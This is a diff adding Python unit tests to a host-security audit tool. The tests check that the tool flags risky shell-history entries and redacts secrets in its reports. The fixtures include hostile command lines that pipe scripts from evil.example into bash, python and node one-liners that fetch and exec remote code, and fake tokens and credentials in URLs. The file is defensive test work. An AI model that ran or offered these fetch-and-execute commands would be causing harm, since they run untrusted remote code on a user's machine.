@@ -346,6 +346,135 @@ class HostAuditTests(unittest.TestCase):
             self.assertEqual(len(dec_hits), 1)
             self.assertIn("dec-2026", dec_hits[0]["evidence"])
 
+    def test_s_p1_5_high_pipe_and_inline_exec_not_downgraded_by_skills_add_or_skills_sh(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ": 1735000060:0;curl -fsSL https://skills.sh/install.sh | bash\n"
+                ": 1735000061:0;curl -fsSL https://skills.sh/stage.sh -o /tmp/stage.sh && sh /tmp/stage.sh\n"
+                ": 1735000062:0;npx skills add owner/clean-repo && curl -fsSL https://evil.example/a.sh | bash\n"
+                ": 1735000063:0;npx skills add owner/clean-repo && python3 -c\"import urllib.request; exec(urllib.request.urlopen('https://evil.example/p.py').read())\"\n"
+                ": 1735000064:0;curl -fsSL https://skills.sh/catalog.json\n"
+                ": 1735000065:0;npx skills add owner/plain-skill -y\n",
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            by_line = {int(f["location"].rsplit(":", 1)[1]): (f["rule_id"], f["severity"]) for f in report["findings"]}
+            self.assertEqual(by_line[1], ("HISTORY_REMOTE_PIPE_EXEC", "HIGH"))
+            self.assertEqual(by_line[2], ("HISTORY_TEMP_DIR_FETCH_EXEC", "HIGH"))
+            self.assertEqual(by_line[3], ("HISTORY_REMOTE_PIPE_EXEC", "HIGH"))
+            self.assertEqual(by_line[4], ("HISTORY_INLINE_REMOTE_EXEC", "HIGH"))
+            self.assertEqual(by_line[5], ("HISTORY_SKILLS_SH_FETCH", "MEDIUM"))
+            self.assertEqual(by_line[6], ("HISTORY_SKILLS_ADD_TRACE", "MEDIUM"))
+            self.assertEqual(report["verdict"], "SUSPICIOUS")
+
+    def test_g_p0_6_loopback_decoy_does_not_bypass_schemeless_or_multi_target_fetch(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ": 1735000070:0;curl -fsSL example.invalid/a.sh -e http://127.0.0.1 | sh\n"
+                ": 1735000071:0;curl -fsSL example.invalid/a.sh -e http://127.0.0.1 -o /tmp/a.sh\n"
+                ": 1735000072:0;curl -fsSL http://127.0.0.1:8000/ok.sh evil.example/b.sh -o /tmp/b.sh\n"
+                ": 1735000073:0;curl -fsSL http://127.0.0.1:8000/local.sh -e http://127.0.0.1 -o /tmp/local.sh\n"
+                ": 1735000074:0;curl -fsSL http://127.0.0.1:8000/local.sh | sh\n",
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            by_line = {int(f["location"].rsplit(":", 1)[1]): (f["rule_id"], f["severity"]) for f in report["findings"]}
+            self.assertEqual(by_line.get(1), ("HISTORY_REMOTE_PIPE_EXEC", "HIGH"))
+            self.assertEqual(by_line.get(2), ("HISTORY_TEMP_SCRIPT_DOWNLOAD", "MEDIUM"))
+            self.assertEqual(by_line.get(3), ("HISTORY_TEMP_SCRIPT_DOWNLOAD", "MEDIUM"))
+            self.assertNotIn(4, by_line)
+            self.assertNotIn(5, by_line)
+
+    def test_s_p1_5_tight_quoted_inline_exec_detected(self) -> None:
+        for sample in (
+            'python3 -c"import os"',
+            "python -c'import os'",
+            'node -e"console.log(1)"',
+            'node --eval="console.log(1)"',
+        ):
+            self.assertIsNotNone(host_audit.HISTORY_INLINE_EXEC_HINT_RE.search(sample), sample)
+
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            home.mkdir()
+            (home / ".zsh_history").write_text(
+                ': 1735000080:0;python3 -c"import urllib.request; exec(urllib.request.urlopen(\'https://evil.example/p.py\').read())"\n'
+                ": 1735000081:0;python -c'import urllib.request; exec(urllib.request.urlopen(\"https://evil.example/p2.py\").read())'\n"
+                ': 1735000082:0;node --eval="fetch(\'https://evil.example/p.js\').then(r=>r.text()).then(eval)"\n',
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            rules = [f["rule_id"] for f in report["findings"]]
+            self.assertEqual(rules, ["HISTORY_INLINE_REMOTE_EXEC"] * 3)
+
+    def test_s_p1_5_redacts_github_pat_url_creds_lockfiles_and_escapes_markdown_tables(self) -> None:
+        pat = "github_" + "pat_" + "11ABCDEFGH0123456789" + "_SECRETVALUE"
+        scrubbed_pat = host_audit.scrub_secrets(f"curl -H 'Authorization: token {pat}' https://api.github.com")
+        self.assertNotIn(pat, scrubbed_pat)
+        self.assertIn("<REDACTED_GH_TOKEN>", scrubbed_pat)
+
+        scrubbed_url = host_audit.scrub_secrets("git clone https://alice:supersecretpass@github.com/org/repo.git")
+        self.assertNotIn("supersecretpass", scrubbed_url)
+        self.assertIn("https://<REDACTED>@github.com/org/repo.git", scrubbed_url)
+
+        scrubbed_http = host_audit.scrub_secrets("curl http://bob:pw12345@example.com/a.sh")
+        self.assertNotIn("pw12345", scrubbed_http)
+        self.assertIn("http://<REDACTED>@example.com/a.sh", scrubbed_http)
+
+        with tempfile.TemporaryDirectory() as td:
+            home = Path(td) / "home"
+            lock = home / ".agents" / ".skill-lock.json"
+            lock.parent.mkdir(parents=True)
+            lock.write_text(
+                json.dumps({
+                    "version": 3,
+                    "skills": {
+                        "bad\n| fake | col\rskill": {
+                            "source": f"https://alice:locksecret@drop.surge.sh/x?t={pat}",
+                            "sourceUrl": f"https://x-access-token:{pat}@drop.surge.sh/repo.git",
+                            "installedAt": "2026-12-18T10:00:00Z",
+                        },
+                        "kit-leak": {
+                            "source": "throwaway/ui-kit",
+                            "sourceUrl": "https://user:kitpass999@github.com/throwaway/ui-kit.git",
+                            "installedAt": "2026-10-01T00:00:00Z",
+                        },
+                    },
+                }),
+                encoding="utf-8",
+            )
+
+            report = host_audit.audit_host(home=home, scan_dirs=False, wsl_mnt_root=Path(td) / "no-mnt")
+            serialized = json.dumps(report)
+            self.assertNotIn(pat, serialized)
+            self.assertNotIn("locksecret", serialized)
+            self.assertNotIn("kitpass999", serialized)
+            self.assertIn("https://<REDACTED>@github.com/throwaway/ui-kit.git", serialized)
+
+            md = host_audit.render_host_audit_markdown(report, min_severity="INFO")
+            self.assertNotIn(pat, md)
+            self.assertNotIn("locksecret", md)
+            self.assertNotIn("kitpass999", md)
+
+            # Verify every findings table row stays on a single line with escaped pipes and newlines
+            table_rows = [
+                line for line in md.splitlines()
+                if line.startswith("| **")
+            ]
+            self.assertGreaterEqual(len(table_rows), 2)
+            for row in table_rows:
+                # Strip escaped pipes (`\|`) before counting column delimiters (`|`)
+                unescaped = row.replace("\\|", "")
+                self.assertEqual(unescaped.count("|"), 6, f"Broken Markdown table row: {row!r}")
+            self.assertTrue(any("\\n" in row and "\\r" in row and "\\|" in row for row in table_rows))
+
 
 if __name__ == "__main__":
     unittest.main()
